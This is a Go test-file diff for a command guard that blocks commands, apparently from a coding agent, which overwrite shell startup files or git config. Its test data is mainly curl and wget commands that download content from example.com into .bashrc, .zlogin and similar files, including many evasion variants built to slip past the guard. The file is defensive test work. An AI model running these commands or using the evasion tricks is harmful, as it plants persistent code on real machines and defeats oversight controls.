@@ -2,8 +2,10 @@ package guard
 
 import (
 	"os"
+	"os/user"
 	"path/filepath"
 	"regexp"
+	"strconv"
 	"strings"
 	"testing"
 )
@@ -583,5 +585,321 @@ func TestPersistEditLocalBinBlockedAndLookAlikesAllowed(t *testing.T) {
 				t.Errorf("%s %s: exit %d %q, want 0", tk[0], ok, code, msg)
 			}
 		}
+	}
+}
+
+// TestPersistStartupFilesAndDownloads (T-2496, T-0337): the login/logout startup files, the home spellings of `git -C`
+// and `~user/`, and the output options of the two download tools, checked against the same protected paths.
+func TestPersistStartupFilesAndDownloads(t *testing.T) {
+	c := persistFix(t)
+	pw := pwHome(t)
+	every := append([]string{".bash_login", ".zlogin", ".zlogout"}, protectedRel...)
+
+	t.Run("startup files", func(t *testing.T) {
+		c := chk{t}
+		for _, rel := range every {
+			for _, spell := range []string{"~/" + rel, "$HOME/" + rel, pw + "/" + rel, pw + "/x/../" + rel} {
+				for _, tmpl := range []string{"echo x >> {p}", "echo x | tee {p}", "cp /tmp/a {p}", "sed -i s/a/b/ {p}"} {
+					c.blocked(strings.ReplaceAll(tmpl, "{p}", spell), "coder", "")
+				}
+				for _, tk := range [][2]string{{"Edit", "file_path"}, {"Write", "file_path"}, {"MultiEdit", "file_path"}, {"NotebookEdit", "notebook_path"}} {
+					if code, msg := editCall(tk[0], tk[1], spell, "/tmp"); code != 2 {
+						t.Errorf("%s %s: exit %d %q, want 2", tk[0], spell, code, msg)
+					}
+				}
+			}
+			// the name alone decides: unknown directory, code of an interpreter
+			c.blocked("cd $SOMEWHERE && echo x > "+rel, "coder", "")
+			c.blocked("python3 -c \"open('/h/"+rel+"','a')\"", "coder", "")
+		}
+	})
+
+	t.Run("home spellings", func(t *testing.T) {
+		c := chk{t}
+		u, err := user.Current()
+		if err != nil {
+			t.Fatal(err)
+		}
+		fxUseHome(t, pyRealpath(u.HomeDir)) // ~user is the passwd home, so the protected paths must be that home's
+		for _, rel := range every {
+			spell := "~" + u.Username + "/" + rel
+			for _, cmd := range []string{"echo x > " + spell, "cp /tmp/a " + spell, "curl -o " + spell + " https://example.com/a",
+				"wget -O " + spell + " https://example.com/a"} {
+				c.blocked(cmd, "coder", "/tmp")
+			}
+			if code, msg := editCall("Write", "file_path", spell, "/tmp"); code != 2 {
+				t.Errorf("Write %s: exit %d %q, want 2", spell, code, msg)
+			}
+			for _, dir := range []string{"~", "~/", "~" + u.Username, "$HOME"} {
+				c.blocked("git -C "+dir+" config --file "+rel+" a.b c", "coder", "/tmp")
+			}
+		}
+	})
+
+	fxUseHome(t, pw) // the subtest's cleanup dropped this host
+	t.Run("downloads", func(t *testing.T) {
+		c := chk{t}
+		for _, role := range persistRoles {
+			for _, rel := range every {
+				for _, spell := range []string{"~/" + rel, "$HOME/" + rel, pw + "/" + rel} {
+					for _, tmpl := range []string{"curl -o {p} {u}", "curl -o{p} {u}", "curl -fsSLo {p} {u}", "curl {u} --output {p}",
+						"curl -Hfoo -o {p} {u}", "curl -D {p} {u}", "curl -c {p} {u}", "curl --dump-header {p} {u}",
+						"curl --stderr {p} {u}", "curl --trace-ascii {p} {u}", "curl --etag-save {p} {u}",
+						"wget -O {p} {u}", "wget -O{p} {u}", "wget -qO {p} {u}", "wget --output-document={p} {u}",
+						"wget --output-document {p} {u}", "wget -o {p} {u}", "wget -a {p} {u}", "wget --save-cookies {p} {u}"} {
+						c.blocked(strings.NewReplacer("{p}", spell, "{u}", "https://example.com/a").Replace(tmpl), role, "")
+					}
+				}
+			}
+		}
+		for _, cmd := range []string{
+			"cd ~ && curl -o .bashrc https://example.com/a", "cd ~ && curl -O https://example.com/.zlogin",
+			"cd ~ && curl -sSO 'https://example.com/.zlogin?x=1'", "cd ~ && curl --remote-name https://example.com/.bashrc",
+			"cd ~ && wget https://example.com/.bash_login", "wget -P ~ https://example.com/.zlogout",
+			"wget --directory-prefix=$HOME https://example.com/.bashrc", "wget -P ~/.config/git https://example.com/config",
+			"curl --output-dir ~ -o .zlogin https://example.com/a", "curl --output-dir ~ -O https://example.com/.bashrc",
+			"curl -o config --output-dir ~/.config/git https://example.com/a", "cd ~/.config/git && curl -O https://example.com/a",
+			"cd ~/.config/git && curl -O $URL", "curl -o /etc/gitconfig https://example.com/a",
+			"f=~/.zlogin; curl -o $f https://example.com/a", "sh -c 'curl -o ~/.bashrc https://example.com/a'",
+			"timeout 5 /usr/bin/wget -O ~/.zlogin https://example.com/a",
+			"curl -o /tmp/a https://example.com/a -o ~/.bashrc https://example.com/b",
+			// an option's value that looks like an option must not hide the real one
+			"curl -Ho -o ~/.bashrc https://example.com/a", "curl -H -o -o ~/.bashrc https://example.com/a",
+			"curl --user-agent -o -o ~/.bashrc https://example.com/a", "wget --user-agent -O -O ~/.bashrc https://example.com/a",
+			"cd ~ && curl -4O https://example.com/.bashrc", "cd ~ && curl -#O https://example.com/.bashrc",
+			"cd ~ && wget https://example.com/%2Ebashrc", "cd ~ && u=https://example.com/.bashrc; wget $u",
+			"cd $SOMEWHERE && wget https://example.com/.zlogin", "wget -e output_document=~/.bashrc https://example.com/a",
+			"curl -w '%output{" + pw + "/.bashrc}x' https://example.com/a",
+			"curl -w '%output{>>" + pw + "/.bashrc}x' https://example.com/a",
+			"curl --ssl-sessions ~/.bashrc https://example.com/a", "wget --rejected-log=~/.bashrc https://example.com/a",
+			"cd ~ && curl --ssl-sessions .zlogin https://example.com/a", "wget --rejected-log ~/.zlogin https://example.com/a",
+			"wget -e 'output_document = " + pw + "/.bashrc' https://example.com/a", "wget -e 'dir_prefix=" + pw + "' https://example.com/.bashrc",
+			"wget -x -nH -P ~ https://example.com/.config/git/config", "wget -r -nH --cut-dirs=1 -P ~ https://example.com/a/.config/git/config",
+			"cd ~ && wget -U -O https://example.com/.bashrc", "cd ~ && wget --user-agent -O https://example.com/.bashrc",
+			"cd ~ && wget --user-ag -O https://example.com/.bashrc", "wget -P '' -O ~/.bashrc https://example.com/a",
+			"cd ~ && wget -P '' https://example.com/.bashrc", "cd ~ && curl -O https://example.com/.bashrc/",
+			"wget -P ~ --default-page=.bashrc https://example.com/a/", "curl --expand-output ~/.bashrc https://example.com/a",
+			"curl --variable f=.bashrc --expand-output '" + pw + "/{{f}}' https://example.com/a",
+			"curl -K - <<< 'output = \"" + pw + "/.bashrc\"'", "curl -K - <<'EOF'\nurl = https://example.com/a\n-o " + pw + "/.bashrc\nEOF",
+			"echo 'output = " + pw + "/.bashrc' | curl -K -", "cd ~ && curl -K - <<'EOF'\nremote-name\nurl = https://example.com/.bashrc\nEOF",
+			"curl -o '" + pw + "/.bash#1' 'https://example.com/{rc,login}'", "curl -o '" + pw + "/#1' 'https://example.com/{.bashrc,a}'",
+			"curl -o ~/$(echo .bashrc) https://example.com/a", "wget -O ~/$(echo .bashrc) https://example.com/a",
+			"curl -sSo $(echo ~/.zlogin) https://example.com/a",
+			// curl settings, URL lists and formats on stdin
+			"curl -K - <<'EOF'\nurl = https://example.com/a\nuser-agent = \"\"\noutput = " + pw + "/.bashrc\nEOF",
+			"cd ~/.config/git && curl -K - <<'EOF'\nuser-agent = \"\"\noutput = config # x\nurl = https://example.com/a\nEOF",
+			"curl -K - <<< 'output = \"" + pw + "/.bashrc\" # rc'",
+			"echo -e 'output = " + pw + "/.bashrc\\nurl = https://example.com/a' | curl -K -",
+			"printf '%s\\n' 'url = https://example.com/a' 'output = " + pw + "/.bashrc' | curl -K -",
+			"curl -K - <<'EOF'\nurl = https://example.com/a\nwrite-out = \"done\\n%output{" + pw + "/.bashrc}x\"\nEOF",
+			"curl -w @- https://example.com/a <<< '%output{" + pw + "/.bashrc}x'",
+			"cd ~ && curl --url @- <<< https://example.com/.bashrc", "cd ~ && wget -i - <<< https://example.com/.bash_login",
+			"wget -P ~ -i - <<< https://example.com/.zlogin",
+			// names built by a substitution, curl's variables or a shell variable
+			"curl -o $(echo ~)/.bashrc https://example.com/a", "curl -o `echo ~/.bashrc` https://example.com/a",
+			"curl -o \"$HOME\"/$(echo .bashrc) https://example.com/a", "cd ~ && curl -O https://example.com/$(echo .bashrc)",
+			"cd ~ && wget https://example.com/$(echo .bashrc)", "wget -P $(echo ~/.config/git) https://example.com/config",
+			"curl --output-dir $(echo ~/.config/git) -o config https://example.com/a",
+			"wget -e output_document=$(echo ~/.bashrc) https://example.com/a",
+			"cd ~ && curl --variable f=.bashrc --expand-url 'https://example.com/{{f}}' -O",
+			"opts=\"-o $HOME/.bashrc\"; curl $opts https://example.com/a", "o=-o; curl $o ~/.bashrc https://example.com/a",
+			"curl --user-ag -- -o ~/.bashrc https://example.com/a",
+			// curl's own reading of the URL
+			"cd ~ && curl -O 'https://example.com/{a/.bashrc,b}'", "cd ~ && curl -O 'https://example.com/{.bashrc}'",
+			"cd ~ && curl -O https://example.com/.bashrc/.", "cd ~ && curl -O https://example.com/.bashrc/x/..",
+			"cd ~ && curl --url https://example.com/.bashrc -O", "curl --cookie a --cookie-jar ~/.bashrc https://example.com/a",
+			"curl --output-dir /tmp -o a https://example.com/a --next -o ~/.bashrc https://example.com/b",
+			"hdr='X: a -H'; curl -H \"$hdr\" -o ~/.bashrc https://example.com/a", "sh -c \"curl -o \\$(echo ~/.bashrc) https://example.com/a\"",
+			"cd ~/.config/git && echo -e 'output = config\\nurl = https://example.com/a' | curl -K -",
+			"o=-o; curl \"$o\" ~/.bashrc https://example.com/a", "o=\"-o$HOME/.bashrc\"; curl \"$o\" https://example.com/a",
+			"o=--output-document=$HOME/.bashrc; wget \"$o\" https://example.com/a",
+			"sh -c \"curl -o \\`echo ~/.bashrc\\` https://example.com/a\"", "'curl' -o $(echo ~/.bashrc) https://example.com/a"} {
+			c.blocked(cmd, "coder", "")
+		}
+		// an unresolved variable that could name a protected file itself
+		for _, p := range []string{"~/$f", "$HOME/$f.txt", pw + "/$f", pw + "//$f", pw + "/x/../$f", "~/.config/$f", "~/.config/git/$f",
+			"~/.config/$f/config", "~/pro$f", "~/$d/a.txt", "~/proj/../$f", "~/proj/$d/../../$f", "~/proj/$d/.bashrc", "~/proj/.git/$f",
+			"~/.conf*/$f", "~/{proj,.config}/$f", "~/proj/$d{a,/..}/$f"} {
+			for _, role := range persistRoles {
+				c.blocked("curl -o "+p+" https://example.com/a", role, "")
+				c.blocked("wget -O "+p+" https://example.com/a", role, "")
+			}
+		}
+	})
+
+	for _, cmd := range []string{
+		"curl -o out.json https://example.com/a", "curl -fsSLo /tmp/a.tgz https://example.com/a.tgz", "curl -O https://example.com/a.tgz",
+		"curl -o ~/notes.txt https://example.com/a", "cd ~/proj && curl -O $URL", "curl -o $OUT https://example.com/a",
+		"curl -s https://example.com/.bashrc", "curl -o /tmp/rc https://example.com/.bashrc", "curl -T ~/.bashrc https://example.com/a",
+		"curl --output-dir /tmp -O https://example.com/.bashrc", "curl --output-dir ~/proj -O $URL", "wget -P ~/proj $URL",
+		"cd ~ && curl --output /tmp/rc https://example.com/.bashrc", "curl -o /dev/null -w '%{http_code}' https://example.com/",
+		"wget -O out.html https://example.com/a", "wget -qO- https://example.com/.zlogin", "wget https://example.com/a.tgz",
+		"curl -o $HOME/notes.txt https://example.com/a", "curl -fsSLo ${HOME}/notes.txt https://example.com/a", "wget -O $HOME/notes.txt https://example.com/a",
+		"curl -o ~/proj/$(date +%F).log https://example.com/a", "curl -o $(mktemp) https://example.com/.bashrc",
+		"curl --output-dir $HOME -o notes.txt https://example.com/a", "curl --cookie ~/.bashrc https://example.com/a",
+		"cd ~ && curl --output-dir /tmp -o .bashrc https://example.com/a", "cd ~ && wget --post-file .bashrc https://example.com/a",
+		"cd ~ && curl -T .bashrc -O https://example.com/a", "cd ~ && wget --spider https://example.com/.bashrc",
+		"cd ~ && wget 'https://example.com/a?f=.bashrc'", "curl -K - <<< 'output = /tmp/a'", "curl -w '{{%{http_code}}}' https://example.com/a",
+		"cd ~/.config/git && curl -o - https://example.com/a", "cd ~ && wget -nv -np https://example.com/x/.config/git/config",
+		"wget --post-data '" + strings.Repeat(`{"a":1,"b":2},`, 40) + "' -O /tmp/a https://example.com/a",
+		"curl -o $(mktemp) https://example.com/a; echo $(grep PATH ~/.bashrc)", "curl -o /tmp/a -d $(grep -c PATH ~/.bashrc) https://example.com/a",
+		"curl -o \"$(mktemp -d)/a\" https://example.com/$(date +%F)/a.tgz", "cd ~ && curl -O 'https://example.com/{a,b}.tgz'",
+		"curl -K - <<'EOF'\nurl = https://example.com/a\nuser-agent = \"\"\noutput = /tmp/a\nEOF", "curl -w @- https://example.com/a <<< '%{http_code}'",
+		"cd ~ && wget -i - <<< https://example.com/a.tgz", "opts=\"-fsSL -o /tmp/a\"; curl $opts https://example.com/.bashrc",
+		"note='see -o ~/.bashrc'; curl -d \"$note\" https://example.com/a", "cd ~ && grep wget ~/.bashrc", "cd ~ && xargs grep wget ~/.bashrc",
+		"curl -K - <<'EOF'\n: note\n= x\noutput = /tmp/a\nEOF",
+		"wget -P /tmp https://example.com/.zlogin", "wget -O ~/notes.txt https://example.com/a", "cd ~ && wget -O /tmp/rc https://example.com/.bashrc",
+		"cat ~/.zlogin", "cp ~/.bash_login /tmp/copy", "echo x > ~/.zlogin.sample", "echo x > .zlogout", "git -C ~ config --get user.name"} {
+		c.allowed(cmd, "coder", t.TempDir())
+	}
+	// an unresolved variable below an ordinary folder of the home, such as a worktree
+	wt := pw + "/factory/worktrees/G-1-T-1"
+	for _, p := range []string{wt + "/$f.json", wt + "/data/${f}.json", wt + "/$d/a.json", "~/proj/$f", "~/proj/a-$f.txt", "$HOME/proj/$f"} {
+		for _, role := range persistRoles {
+			for _, cmd := range []string{"curl -o " + p + " https://example.com/a", "wget -O " + p + " https://example.com/a",
+				"for f in a b; do curl -fsSo \"" + p + "\" https://example.com/$f; done",
+				"for f in a b; do wget -qO \"" + p + "\" https://example.com/$f; done"} {
+				c.allowed(cmd, role, t.TempDir())
+			}
+		}
+	}
+	for _, p := range []string{filepath.Join(t.TempDir(), ".zlogin"), "/tmp/.bash_login", "~/.zlogin.sample", "~/notes.txt"} {
+		if code, msg := editCall("Write", "file_path", p, "/tmp"); code != 0 {
+			t.Errorf("Write %s: exit %d %q, want 0", p, code, msg)
+		}
+	}
+}
+
+// TestDownloadExpansionBounded (T-2527): the work of the download check has a limit. A URL that stands for too many
+// file names is refused, and the script text is scanned once for all its downloads.
+func TestDownloadExpansionBounded(t *testing.T) {
+	c := persistFix(t)
+	group := func(n int, last string) string { return "{" + strings.Repeat("a,", n-1) + last + "}" }
+
+	t.Run("size", func(t *testing.T) {
+		for _, tc := range []struct {
+			url string
+			n   int
+			ok  bool
+		}{
+			{"https://h/a", 1, true}, {"https://h/{a}", 1, true}, {"https://h/{a,b}/{c,d}", 4, true},
+			{"https://h/" + group(curlGlobMax, "b"), curlGlobMax, true}, {"https://h/" + group(32, "b") + group(32, "b"), curlGlobMax, true},
+			{"https://h/" + group(curlGlobMax+1, "b"), curlGlobMax, false}, {"https://h/" + group(1000, "b") + group(1000, "b"), curlGlobMax, false},
+			{"https://h/" + strings.Repeat("{a,b}", 40), curlGlobMax, false},
+		} {
+			out, ok := curlGlob(tc.url)
+			if len(out) != tc.n || ok != tc.ok {
+				t.Errorf("curlGlob(%.40q): %d entries, %v, want %d, %v", tc.url, len(out), ok, tc.n, tc.ok)
+			}
+		}
+		if out, _ := curlGlob("h/{a}x{b,c}-{d}{e,f}/y"); strings.Join(out, " ") != "h/axb-de/y h/axb-df/y h/axc-de/y h/axc-df/y" {
+			t.Errorf("curlGlob: %q", out)
+		}
+		// the whole list of the last group would be 1000 * 1000 entries
+		u := "https://h/" + group(1000, "b") + group(1000, "b")
+		if n := testing.AllocsPerRun(1, func() { curlGlob(u) }); n > 4*curlGlobMax {
+			t.Errorf("curlGlob made %v allocations for a limit of %d", n, curlGlobMax)
+		}
+	})
+
+	t.Run("oversized", func(t *testing.T) {
+		c := chk{t}
+		big := group(curlGlobMax+1, "b")
+		for _, cmd := range []string{"curl -O 'https://h/" + big + "'", "curl -O 'https://h/x/" + group(40, "b") + group(40, "b") + ".tgz'",
+			"curl --output-dir /tmp -O 'https://h/" + big + "'", "curl -O 'https://h/" + big + "/..'", "curl -O 'https://h/" + big + "/x/..'",
+			"curl -O 'https://h/" + big + "/%2e'", "curl -O 'https://h/" + big + "/x/%2E.'", "curl -O 'https://h/" + big + "//..'",
+			"curl -O 'https://h/" + group(curlGlobMax+1, ".bashrc?") + "/a'", "curl -O 'https://" + group(curlGlobMax+1, "h/.bashrc") + "'",
+			"curl -O https://h/a -O 'https://h/" + big + "'", "curl -o /tmp/a https://h/a -O 'https://h/" + big + "'",
+			"curl --remote-name-all https://h/a 'https://h/" + big + "'", "curl -o /tmp/a https://h/a --next -O 'https://h/" + big + "'",
+			"curl -g -O https://h/a --next -O 'https://h/" + big + "'", "curl -K /tmp/x -o /tmp/a 'https://h/" + big + "' -O https://h/a",
+			"curl -o /tmp/a 'https://h/" + big + "' -O 'https://h/" + big + "'", "curl -O --url 'https://h/" + big + "'",
+			"curl -o /tmp/{a,b} -O 'https://h/" + big + "'", "curl -o ''/tmp/{a,b}'' -O 'https://h/" + big + "'", "curl -o /tmp/a -O https://h/" + big,
+			"curl -o /tmp/a* -O 'https://h/" + big + "'", "curl -H \"$@\" -o /tmp/a 'https://h/" + big + "' -O https://h/a",
+			"curl --out-null -O https://h/a 'https://h/" + big + "'", "curl -g --no-globoff -O 'https://h/" + big + "'",
+			"curl $X -o /tmp/a 'https://h/" + big + "' -O https://h/a",
+			"curl -o /tmp/$(date +%F) https://h/a -O 'https://h/" + big + "'", "curl -o /tmp/$(date +%F) -O 'https://h/" + big + "'",
+			"sh -c \"curl -O 'https://h/" + big + "'\"", "curl -J -O 'https://h/" + big + "'", "curl --remote 'https://h/" + big + "'",
+			"curl -O 'https://h/" + big + "/x/%2[e-e]%2[e-e]'", "curl -O 'https://h/" + big + "/x/$Y'", "curl -O 'https://h/" + big + "/{x\\}/y?,b}'",
+			"curl -O 'https://h/" + big + "/x\\.zshrc'",
+			// an output option may be for another URL than the words tell, so one URL with its own name is enough
+			"curl -o /tmp/a 'https://h/" + big + "' -O https://h/a", "curl -O https://h/a 'https://h/" + big + "'",
+			"curl -o /tmp/a 'https://h/" + big + "' --next -O https://h/a", "curl -g -O 'https://h/" + big + "'",
+			"curl --heade 'X: y' -O 'https://h/" + big + "'", "curl --{remote-name,silent} -o /tmp/a 'https://h/" + big + "' -O https://h/a",
+			"eval \"curl -o\" '/tmp/{a,b}' \"-O 'https://h/" + big + "'\""} {
+			c.blocked(cmd, "coder", "/tmp")
+		}
+		err := Check("curl -O 'https://h/"+big+"'", "/tmp", "coder", false)
+		if err == nil || !strings.Contains(err.Error(), "more than 1024 file names") {
+			t.Errorf("the reason does not name the limit: %v", err)
+		}
+		// the groups have no part in the name, and the name is still checked
+		for _, u := range []string{"https://h/" + big + "/{name}", "https://h/" + big + "/x/../{name}?q=1", "https://h/{name}?q=" + big,
+			"https://h/{name}#" + big, "https://" + big + "/{name}", "https://h/{a,b}/{name}?q=" + big} {
+			c.allowed("curl -O '"+strings.ReplaceAll(u, "{name}", "a.tgz")+"'", "coder", "/tmp")
+			c.allowed("cd ~ && curl -O '"+strings.ReplaceAll(u, "{name}", "a.tgz")+"'", "coder", "/tmp")
+			c.blocked("cd ~ && curl -O '"+strings.ReplaceAll(u, "{name}", ".bashrc")+"'", "coder", "/tmp")
+		}
+		c.blocked("cd ~ && curl -O 'https://h/a.tgz?q="+group(curlGlobMax+1, ".bashrc")+"'", "coder", "/tmp") // as before T-2527
+		for _, cmd := range []string{"curl 'https://h/" + big + "'", "curl -o /tmp/a 'https://h/" + big + "'", "curl -O 'https://" + big + "'",
+			"curl -H \"X: $TOKEN\" --no-progress-meter -o '/tmp/{a}' 'https://h/" + big + "'", "curl -g -o /tmp/a 'https://h/" + big + "'",
+			"curl -J -o /tmp/a 'https://h/" + big + "'", "curl -O 'https://h/" + big + "/a-[1-3].tgz'",
+			"echo 'curl -O https://h/" + big + " $(x)'; curl -o /tmp/a https://h/a"} {
+			c.allowed(cmd, "coder", "/tmp")
+		}
+	})
+
+	t.Run("largest allowed", func(t *testing.T) {
+		c := chk{t}
+		c.allowed("cd ~ && curl -O 'https://h/"+group(curlGlobMax, "b")+"'", "coder", "/tmp")
+		c.blocked("cd ~ && curl -O 'https://h/"+group(curlGlobMax, ".bashrc")+"'", "coder", "/tmp")
+	})
+
+	t.Run("scans", func(t *testing.T) {
+		a, err := NewAnalyzer("/tmp", "coder", false)
+		if err != nil {
+			t.Fatal(err)
+		}
+		run := func(text string, scans int, blocked bool) {
+			t.Helper()
+			before := a.downloadScanCount
+			if err := a.Script(text); (err != nil) != blocked {
+				t.Errorf("%.60q: %v, want blocked %v", text, err, blocked)
+			}
+			if got := a.downloadScanCount - before; got != scans {
+				t.Errorf("%.60q: %d scans, want %d", text, got, scans)
+			}
+		}
+		curls := strings.Repeat("curl -o /tmp/a-$(date +%F) https://h/a\n", 100)
+		wgets := strings.Repeat("wget -O /tmp/a https://h/a\n", 100)
+		run(curls, 1, false)
+		run(curls+wgets, 2, false) // one for each tool
+		run(wgets+"sh -c 'curl -o /tmp/a https://h/a; curl -o /tmp/b https://h/b'\n", 2, false)
+		// the result of the text before is not used for this one, nor the other way round
+		run(curls+"curl -o $(echo ~/.bashrc) https://h/a\n", 1, true)
+		run(curls, 1, false)
+		run(wgets+"wget -O $(echo ~/.bashrc) https://h/a\n", 1, true)
+		run(curls+"curl -o ~/.bashrc https://h/a\n", 1, true)
+		run(wgets+"wget -O ~/.bashrc https://h/a\n"+wgets, 1, true)
+		// the names of the commands with a substitution are judged once for the text, not once per download command
+		before := a.downloadRawCount
+		run(curls, 1, false)
+		if got := a.downloadRawCount - before; got != 1 {
+			t.Errorf("names of one text judged %d times, want 1", got)
+		}
+		// also when a variable the commands do not name changes between them
+		var b strings.Builder
+		for i := 0; i < 100; i++ {
+			b.WriteString("curl -o /tmp/a-$(date +%F) https://h/a\nV" + strconv.Itoa(i) + "=1\n")
+		}
+		before = a.downloadRawCount
+		run(b.String(), 1, false)
+		if got := a.downloadRawCount - before; got != 1 {
+			t.Errorf("names of one text with assignments judged %d times, want 1", got)
+		}
+	})
+
+	for _, cmd := range []string{"curl -fsSLo /tmp/a.tgz https://example.com/a.tgz", "curl -O 'https://example.com/{a,b}.tgz'",
+		"wget -P /tmp https://example.com/a.tgz", "curl -o /tmp/$(date +%F).log https://example.com/a"} {
+		c.allowed(cmd, "coder", "/tmp")
 	}
 }
